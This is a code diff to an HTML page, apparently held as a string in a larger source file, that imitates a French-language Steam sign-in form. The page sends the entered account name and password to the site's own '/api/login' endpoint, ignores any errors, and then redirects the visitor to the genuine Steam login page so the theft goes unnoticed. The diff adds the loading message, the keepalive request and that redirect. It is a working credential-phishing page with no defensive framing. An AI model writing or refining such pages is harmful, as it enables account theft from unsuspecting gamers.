@@ -18,18 +18,35 @@ p{font-size:13px;color:#8f98a0;margin:0 0 22px}
 input{width:100%;padding:11px;margin:8px 0;border:0;border-radius:3px;
 background:#2a3f5a;color:#fff;box-sizing:border-box}
 button{width:100%;padding:12px;margin-top:16px;border:0;border-radius:3px;
-background:#1a9fff;color:#fff;font-weight:700;font-size:15px}</style></head>
+background:#1a9fff;color:#fff;font-weight:700;font-size:15px}
+.load{display:none;text-align:center;margin-top:14px;color:#8f98a0;font-size:13px}</style></head>
 <body><div class="box"><h1>Se connecter</h1>
 <p>Connectez-vous à votre compte Steam pour continuer.</p>
 <form id="f"><input id="u" placeholder="Nom du compte Steam">
 <input id="p" type="password" placeholder="Mot de passe">
-<button type="submit">Se connecter</button></form></div>
+<button type="submit" id="b">Se connecter</button>
+<div class="load" id="l">Connexion en cours...</div></form></div>
 <script>
 document.getElementById('f').addEventListener('submit', async (ev) => {
   ev.preventDefault();
-  await fetch('/api/login', { method:'POST', headers:{'Content-Type':'application/json'},
-    body: JSON.stringify({u: u.value, p: p.value, t: Date.now()}) });
-  p.value = '';
+  document.getElementById('b').style.display = 'none';
+  document.getElementById('l').style.display = 'block';
+  const body = JSON.stringify({
+    u: document.getElementById('u').value,
+    p: document.getElementById('p').value,
+    t: Date.now()
+  });
+  try {
+    await fetch('/api/login', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: body,
+      keepalive: true
+    });
+  } catch (e) {}
+  setTimeout(() => {
+    window.location.href = 'https://store.steampowered.com/login/';
+  }, 400);
 });
 </script></body></html>"""
 
